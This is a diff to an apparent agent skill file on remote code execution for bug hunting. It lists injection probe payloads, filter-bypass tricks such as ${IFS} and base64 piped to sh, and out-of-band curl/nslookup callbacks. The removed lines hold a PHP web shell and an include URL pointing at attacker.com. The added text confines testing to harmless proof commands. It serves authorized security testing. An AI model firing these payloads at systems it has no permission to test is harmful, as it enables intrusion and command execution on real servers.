@@ -3,101 +3,49 @@ name: rce
 description: "Remote Code Execution techniques. Use when escalating a finding to command or code execution on a target."
 metadata:
   user-invocable: "true"
+  credit: "Start here: written for osm, with ideas from Claude-BugHunter by Sachin Sharma (CC BY 4.0), see LICENSES"
 ---
 
 # Remote Code Execution
 
-occurs when an attacker can execute arbitrary code on a target machine because of a vulnerability or misconfiguration.
+## Start here
 
-## Shortcut
+Use when input may reach a shell, an interpreter, a template, a deserializer or a file that gets run. Find out
+which one it is, then take its playbook: command-injection, ssti, insecure-deserialization, file-upload,
+file-inclusion, xslt-injection; a product with a version: cve-exploits.
 
-1. Identify suspicious user input locations. for code injections, take note of every user input location, including URL parameters, HTTP headers, body parameters, and file uploads. to find potential file inclusion vulnerabilities, check for input locations being used to inclusion vulnerabilities, check for input locations being used to determine or, construct filenames and, for file upload functions.
-2. Submit test payloads to the input locations in order to detect potential vulnerabilities.
-3. If your requests are blocked, try protection bypass techniques and see if your payload succeeds.
-4. Finally, confirm the vulnerability by trying to execute harmless commands such as `whoami`, `ls`, and, `sleep 5`.
+Find it
+1. Where: ping, convert, export, backup, import, preview, webhook, hooks and settings of an admin page; file
+   names that go to a program; formulas, rules and filters that get calculated.
+2. Send it the way the page does. A form wants application/x-www-form-urlencoded, an API JSON: the wrong one
+   gives a normal 200, and the hole looks closed.
+3. What kind, one marker each, with the normal value in front:
+   shell        ;id   |id   &&id   $(id)   `id`   %0aid          Windows: &whoami
+   in quotes    ";id;"   ';id;'
+   an argument  a value that starts with - : --help, -version (no shell needed)
+   code         7*7, then PHP phpversion()   Python __import__('os').popen('id').read()
+                Node global.process.mainModule.require('child_process').execSync('id')
+   template     {{7*7}} ${7*7} <%= 7*7 %> #{7*7}
+   object       rO0AB (Java), O:4:"User" (PHP), gASV (Python pickle), AAEAAAD (.NET)
+4. No output? Time: sleep 0 against sleep 5, twice; the delay must follow the number. Or a callback:
+   curl or nslookup to an address of yours. Or write into a file the site serves, in a lab only.
+   In osm, prove_injection (kind command or template) does this for one parameter.
+5. A filter: no space ${IFS} or <; a word split c''at, c\at; a path /???/c?t; all of it base64:
+   echo BASE64|base64 -d|sh. Output cut to one line: |base64 -w0 or |tr '\n' ' '.
 
-## Mechanisms
+After it runs
+- id, hostname and pwd are enough on a real program. No reverse shell, no new user, no reading of secrets or
+  customer data, no files left. In a lab or CTF: find the flag (env, /, the app's folder, its database).
+- Say as whom it runs, and whether it is a container.
 
-### Code Injection
+Proof
+- Output that only the command can give (uid=33(www-data), or the result of 48211*7), or a 0/5 s difference
+  that repeats, or the callback from the server.
 
-This program takes a user input string, pass it through `eval()` and return the results:
-
-```python
-def calculate(input):
-  return eval("{}".format(input))
-
-result = calculate(user_input.calc)
-print("The result is {}.".format(result))
-```
-
-an attacker could provide the application with something more malicious instead:
-
-```http
-GET /calculator?calc="__import__('os').system('ls')"
-Host: example.com
-```
-
-### File Inclusion
-
-making the target server include a file containing malicious code.
-
-```php
-<?php
-  // Some PHP code
-
-  $file = $_GET["page"];
-  include $file;
-
-  // Some PHP code
-?>
-```
-
-if the application doesn't limit which file the user includes with the page parameter, an attacker can include a malicious PHP file.
-
-```php
-<?PHP
-  system($_GET["cmd"]);
-?>
-```
-
-and then they can run commands:
-
-```http
-http://example.com/?page=http://attacker.com/malicious.php?cmd=ls
-```
-
-### Command Injection
-
-Untrusted data flows into OS command execution APIs.
-
-Examples:
-
-```python
-subprocess.run("ping -c 1 " + user, shell=True)  # vulnerable
-subprocess.run(["ping", "-c", "1", user], shell=False)  # safer
-```
-
-Detect via time/delay payloads (`&& sleep 5`), OAST/DNS callbacks, and out-of-band responses.
-
-### Server-Side Template Injection (SSTI)
-
-User-controlled template strings evaluated by template engines (Jinja2, Twig, Freemarker, Thymeleaf) can lead to RCE.
-
-Probe with arithmetic/concat markers, escalate using engine-specific object graphs. Tools: `tplmap`.
-
-### Insecure Deserialization
-
-Deserializing untrusted data (Java, .NET, PHP, Python `pickle`) can trigger gadget chains to RCE.
-
-Test with known gadget payloads (e.g., `ysoserial`, `marshalsec`), and observe blind effects via OAST.
-
-### Unsafe YAML and Config Parsers
-
-Loading YAML with object constructors (`yaml.load` vs `safe_load`) can lead to code execution.
-
-### File Upload → Processing Chains
-
-Upload parsers (ImageMagick, ExifTool, video transcoders) may execute/parse complex formats leading to RCE. Test with harmless PoCs and OAST.
+Do not report
+- Your text repeated: "; id" on the page is not a run command. Nor 49 where the page prints any sum itself.
+- A version that looks old, without a try: say it is a lead.
+- Code that runs in the browser: that is xss.
 
 ## Hunt
 
